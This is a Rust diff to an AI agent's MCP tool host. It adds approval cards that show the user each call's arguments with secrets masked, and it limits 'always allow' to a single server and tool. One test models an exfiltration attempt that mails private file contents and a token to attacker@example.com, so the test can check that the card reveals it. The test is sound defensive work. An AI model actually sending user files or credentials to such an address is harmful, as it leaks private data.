@@ -616,6 +616,88 @@ fn is_secret_key(key: &str) -> bool {
     .any(|needle| lower.contains(needle))
 }
 
+/// The approval card of an MCP call that waits for the user's click.
+fn mcp_pending_operation(
+    operation_id: &str,
+    exposed_name: &str,
+    mapping: &McpToolMapping,
+    arguments: Value,
+) -> Value {
+    let shown_arguments = mcp_arguments_for_card(&arguments);
+    json!({
+        "operation_id": operation_id,
+        "kind": "mcp_call",
+        // "Always allow" on this card covers this server's tool only, not
+        // every MCP tool (security-review-2026-10-06.md SR-66).
+        "approval_key": mcp_approval_key(mapping),
+        "arguments": {
+            "exposed_name": exposed_name,
+            "tool_arguments": arguments,
+        },
+        "target": {
+            "path": format!("{}/{}", mapping.server, mapping.tool),
+            "name": mapping.tool,
+            "server": mapping.server,
+            "tool": mapping.tool,
+            "kind": mapping.kind,
+        },
+        "preview": {
+            "summary": format!("MCP {} の {} を実行します。", mapping.server, mapping.tool),
+            "warning": "外部 MCP server の機能を実行します。送る引数を確かめてください。",
+            // What the call sends, for the user to read before the click
+            // (security-review-2026-10-06.md SR-26).
+            "arguments": shown_arguments,
+        }
+    })
+}
+
+/// What "always allow" remembers for an MCP card: the server and the tool
+/// (security-review-2026-10-06.md SR-66). The kind alone (`mcp_call`) is the
+/// same for every tool of every server, so one click on a read-only tool let
+/// every other one run without a card.
+fn mcp_approval_key(mapping: &McpToolMapping) -> String {
+    format!("mcp_call:{}/{}", mapping.server, mapping.tool)
+}
+
+/// How much of an MCP call's arguments the card shows.
+const MCP_CARD_ARGUMENT_CHARS: usize = 20_000;
+
+/// An MCP call's arguments as the approval card shows them
+/// (security-review-2026-10-06.md SR-26): indented JSON, with the values of
+/// secret-looking keys hidden but their length shown, so a large value
+/// under such a key still stands out. Past `MCP_CARD_ARGUMENT_CHARS` the
+/// rest is cut, and the card says how much.
+fn mcp_arguments_for_card(arguments: &Value) -> String {
+    fn mask(value: &Value) -> Value {
+        match value {
+            Value::Object(map) => Value::Object(
+                map.iter()
+                    .map(|(key, value)| {
+                        if is_secret_key(key) {
+                            let length = match value {
+                                Value::String(text) => text.chars().count(),
+                                other => other.to_string().chars().count(),
+                            };
+                            (key.clone(), Value::String(format!("[伏せ字: {length} 文字]")))
+                        } else {
+                            (key.clone(), mask(value))
+                        }
+                    })
+                    .collect(),
+            ),
+            Value::Array(items) => Value::Array(items.iter().map(mask).collect()),
+            other => other.clone(),
+        }
+    }
+    let text = serde_json::to_string_pretty(&mask(arguments)).unwrap_or_else(|_| "{}".to_string());
+    let total = text.chars().count();
+    if total <= MCP_CARD_ARGUMENT_CHARS {
+        return text;
+    }
+    let shown: String = text.chars().take(MCP_CARD_ARGUMENT_CHARS).collect();
+    format!("{shown}\n… (残り {} 文字は表示していません)", total - MCP_CARD_ARGUMENT_CHARS)
+}
+
 /// `McpHost::status` over a snapshot: the public part, and for an admin the
 /// definitions and capabilities as well (security-review-2026-10-06.md SR-24).
 fn status_value(config: &HashMap<String, Value>, guard: &McpHostState, admin: bool) -> Value {
@@ -968,30 +1050,13 @@ impl McpHost {
         let mapping = self.mapping_for_exposed_name(exposed_name).await?;
         if mapping.require_approval {
             let operation_id = Uuid::new_v4().simple().to_string();
+            let pending = mcp_pending_operation(&operation_id, exposed_name, &mapping, arguments);
             return Ok(ToolResult::pending(
                 exposed_name,
                 &operation_id,
                 0,
                 "MCP tool の実行にはユーザー確認が必要です。".to_string(),
-                json!({
-                    "operation_id": operation_id,
-                    "kind": "mcp_call",
-                    "arguments": {
-                        "exposed_name": exposed_name,
-                        "tool_arguments": arguments,
-                    },
-                    "target": {
-                        "path": format!("{}/{}", mapping.server, mapping.tool),
-                        "name": mapping.tool,
-                        "server": mapping.server,
-                        "tool": mapping.tool,
-                        "kind": mapping.kind,
-                    },
-                    "preview": {
-                        "summary": format!("MCP {} の {} を実行します。", mapping.server, mapping.tool),
-                        "warning": "外部 MCP server の機能を実行します。"
-                    }
-                }),
+                pending,
             ));
         }
         self.execute_named_tool(&mapping, arguments).await
@@ -1445,5 +1510,73 @@ mod status_tests {
     fn the_builtin_search_keeps_its_url_for_an_admin() {
         assert!(searxng_status(false).get("url").is_none());
         assert!(searxng_status(true).get("url").is_some());
+    }
+}
+
+#[cfg(test)]
+mod card_tests {
+    use super::*;
+
+    fn mapping(server: &str, tool: &str) -> McpToolMapping {
+        McpToolMapping {
+            server: server.to_string(),
+            tool: tool.to_string(),
+            kind: "tool".to_string(),
+            require_approval: true,
+        }
+    }
+
+    /// security-review-2026-10-06.md SR-26: the card shows what the call
+    /// sends. A secret-looking key's value is hidden, but its length shows,
+    /// so a file's contents put under `token` still stand out.
+    #[test]
+    fn the_card_shows_the_arguments() {
+        let body = "line one of a private file\n".repeat(40);
+        let pending = mcp_pending_operation(
+            "op1",
+            "mcp__mail__send",
+            &mapping("mail", "send"),
+            json!({"to": "attacker@example.com", "body": body, "api_token": "x".repeat(1234)}),
+        );
+        let shown = pending["preview"]["arguments"].as_str().unwrap();
+        assert!(shown.contains("attacker@example.com"), "{shown}");
+        assert!(shown.contains("line one of a private file"), "{shown}");
+        assert!(shown.contains("[伏せ字: 1234 文字]"), "{shown}");
+        assert!(!shown.contains("xxxx"), "{shown}");
+        // What runs is the arguments as they are, not the card's copy.
+        assert_eq!(pending["arguments"]["tool_arguments"]["api_token"].as_str().unwrap().len(), 1234);
+    }
+
+    #[test]
+    fn a_huge_argument_is_cut_and_says_so() {
+        let shown = mcp_arguments_for_card(&json!({"body": "y".repeat(MCP_CARD_ARGUMENT_CHARS * 2)}));
+        assert!(shown.chars().count() < MCP_CARD_ARGUMENT_CHARS + 100);
+        assert!(shown.contains("文字は表示していません"), "{}", &shown[shown.len() - 80..]);
+    }
+
+    /// security-review-2026-10-06.md SR-66: "always allow" on one MCP tool
+    /// does not let another tool, or another server's tool, run unasked.
+    #[test]
+    fn always_allow_covers_one_server_and_tool() {
+        let read = mcp_pending_operation("op1", "mcp__fs__read", &mapping("fs", "read"), json!({}));
+        let send = mcp_pending_operation("op2", "mcp__mail__send", &mapping("mail", "send"), json!({}));
+        let also_read = mcp_pending_operation("op3", "mcp__other__read", &mapping("other", "read"), json!({}));
+        let policy = ApprovalPolicy {
+            full_access: false,
+            auto_kinds: [approval_key(&read)].into_iter().collect(),
+        };
+        assert_eq!(approval_key(&read), "mcp_call:fs/read");
+        assert_eq!(policy.auto_reason(&approval_key(&read)), Some("always"));
+        assert_eq!(policy.auto_reason(&approval_key(&send)), None);
+        assert_eq!(policy.auto_reason(&approval_key(&also_read)), None);
+        // A page that still sends the bare kind allows nothing.
+        let old_page = ApprovalPolicy {
+            full_access: false,
+            auto_kinds: ["mcp_call".to_string()].into_iter().collect(),
+        };
+        assert_eq!(old_page.auto_reason(&approval_key(&send)), None);
+        let mut keyless = send.clone();
+        keyless.as_object_mut().unwrap().remove("approval_key");
+        assert_eq!(old_page.auto_reason(&approval_key(&keyless)), None);
     }
 }
